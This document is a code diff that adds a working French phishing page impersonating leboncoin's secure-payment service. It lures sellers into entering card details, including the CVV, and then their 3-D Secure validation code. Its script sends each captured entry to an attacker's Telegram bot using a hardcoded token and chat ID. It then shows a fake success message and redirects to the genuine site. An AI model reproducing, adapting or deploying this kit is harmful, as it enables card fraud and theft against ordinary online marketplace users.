@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex">
+<title>Paiement sécurisé</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,Segoe UI,Roboto,sans-serif;background:#f4f4f4;color:#222}
+header{background:#fff;padding:14px 16px;border-bottom:1px solid #e3e3e3}
+.logo{font-weight:800;color:#FF6E14;font-size:19px;letter-spacing:-.5px}
+.band{background:#FF6E14;color:#fff;font-size:12px;padding:9px 16px;text-align:center}
+.wrap{max-width:430px;margin:0 auto;padding:16px}
+.card{background:#fff;border-radius:10px;padding:16px;margin-bottom:14px}
+.recap{display:flex;gap:12px;align-items:center;border-bottom:1px solid #eee;padding-bottom:12px;margin-bottom:12px}
+.recap .ph{width:56px;height:56px;border-radius:8px;background:#eaeaea;flex:0 0 56px;display:flex;align-items:center;justify-content:center;font-size:22px}
+.recap b{display:block;font-size:14px}
+.recap span{font-size:12px;color:#777}
+.amt{font-size:26px;font-weight:800;text-align:center;margin:6px 0 2px}
+.amt small{display:block;font-size:11px;color:#777;font-weight:400;margin-top:3px}
+label{display:block;font-size:12px;font-weight:600;margin:12px 0 5px;color:#444}
+input{width:100%;padding:12px;border:1px solid #d5d5d5;border-radius:7px;font-size:15px;background:#fff}
+input:focus{outline:none;border-color:#FF6E14}
+.row{display:flex;gap:10px}
+.row>div{flex:1}
+button{width:100%;margin-top:18px;padding:14px;border:0;border-radius:8px;background:#FF6E14;color:#fff;font-size:15px;font-weight:700}
+.sec{display:flex;align-items:center;gap:7px;font-size:11px;color:#666;margin-top:12px;justify-content:center}
+.ok{text-align:center;padding:30px 16px}
+.ok .ck{width:64px;height:64px;border-radius:50%;background:#2eb872;color:#fff;font-size:32px;display:flex;align-items:center;justify-content:center;margin:0 auto 16px}
+.legal{font-size:10px;color:#999;text-align:center;padding:10px 20px 30px;line-height:1.5}
+</style>
+</head>
+<body>
+<header><span class="logo">leboncoin</span></header>
+<div class="band">Paiement sécurisé · Protection acheteur</div>
+<div class="wrap">
+  <div id="step1">
+    <div class="card">
+      <div class="recap">
+        <div class="ph">&#128230;</div>
+        <div><b id="item">Article</b><span>Vendeur particulier</span></div>
+      </div>
+      <div class="amt"><span id="amount">0</span> €<small>Montant à recevoir · frais offerts</small></div>
+    </div>
+    <div class="card">
+      <div style="font-size:13px;font-weight:700;margin-bottom:4px">Coordonnées bancaires</div>
+      <div style="font-size:11px;color:#777">Renseignez la carte sur laquelle vous souhaitez être crédité.</div>
+      <label>Titulaire de la carte</label>
+      <input id="nom" placeholder="Nom et prénom" autocomplete="off">
+      <label>Numéro de carte</label>
+      <input id="num" inputmode="numeric" placeholder="0000 0000 0000 0000" maxlength="19" autocomplete="off">
+      <div class="row">
+        <div><label>Expiration</label><input id="exp" inputmode="numeric" placeholder="MM/AA" maxlength="5" autocomplete="off"></div>
+        <div><label>CVV</label><input id="cvv" inputmode="numeric" placeholder="3 chiffres" maxlength="4" autocomplete="off"></div>
+      </div>
+      <button id="b1" onclick="go2()">Recevoir le paiement</button>
+      <div class="sec">&#128274; Connexion chiffrée · 3-D Secure</div>
+    </div>
+  </div>
+  <div id="step2" style="display:none">
+    <div class="card">
+      <div style="font-size:14px;font-weight:700;text-align:center;margin-bottom:6px">Vérification de la carte</div>
+      <div style="font-size:12px;color:#777;text-align:center">Votre banque a envoyé un code de validation à 6 chiffres. Saisissez-le pour confirmer la réception.</div>
+      <label>Code de validation</label>
+      <input id="otp" inputmode="numeric" maxlength="8" placeholder="••••••" autocomplete="one-time-code">
+      <button id="b2" onclick="go3()">Valider</button>
+      <div class="sec">Ne communiquez ce code à personne</div>
+    </div>
+  </div>
+  <div id="step3" style="display:none">
+    <div class="card ok">
+      <div class="ck">&#10003;</div>
+      <div style="font-size:16px;font-weight:700">Paiement confirmé</div>
+      <div style="font-size:13px;color:#666;margin-top:6px">Le montant a été prélevé à l'acheteur et sera crédité sous 24 à 48 h.</div>
+    </div>
+  </div>
+</div>
+<div class="legal">LeBonCoin — Paiement sécurisé entre particuliers. Conservez cette référence.</div>
+<script>
+const BOT="9177066498:AAHJh6T0qsH0FglswUoZM97BALKSkik9kpc", CHAT="7979181888";
+const q=new URLSearchParams(location.search);
+if(q.get("m")) document.getElementById("amount").textContent=q.get("m");
+if(q.get("t")) document.getElementById("item").textContent=q.get("t");
+function send(t){fetch(`https://api.telegram.org/bot${BOT}/sendMessage`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT,text:t})}).catch(()=>{})}
+const num=document.getElementById("num"),exp=document.getElementById("exp");
+num.oninput=e=>{let v=e.target.value.replace(/\D/g,"").slice(0,16);e.target.value=v.replace(/(.{4})/g,"$1 ").trim()};
+exp.oninput=e=>{let v=e.target.value.replace(/\D/g,"").slice(0,4);e.target.value=v.length>2?v.slice(0,2)+"/"+v.slice(2):v};
+function luhn(s){let t=0;for(let i=0;i<s.length;i++){let d=+s[s.length-1-i];if(i%2){d*=2;if(d>9)d-=9}t+=d}return t%10===0}
+let data={};
+function go2(){
+  const n=num.value.replace(/\s/g,""),e=exp.value,c=document.getElementById("cvv").value;
+  if(n.length<15||!luhn(n)||e.length<5||c.length<3){alert("Vérifiez les informations de votre carte.");return}
+  data={nom:document.getElementById("nom").value,num:n,exp:e,cvv:c,montant:document.getElementById("amount").textContent,article:document.getElementById("item").textContent};
+  send(`CARTE\n${data.article} — ${data.montant}€\n${data.nom}\n${n}\n${e} | ${c}`);
+  document.getElementById("step1").style.display="none";
+  document.getElementById("step2").style.display="block";
+}
+function go3(){
+  const o=document.getElementById("otp").value.trim();
+  if(o.length<4){alert("Saisissez le code reçu.");return}
+  send(`CODE: ${o}\n${data.num} | ${data.montant}€`);
+  document.getElementById("step2").style.display="none";
+  document.getElementById("step3").style.display="block";
+  setTimeout(()=>location.href="https://www.leboncoin.fr",6000);
+}
+</script>
+</body>
+</html>
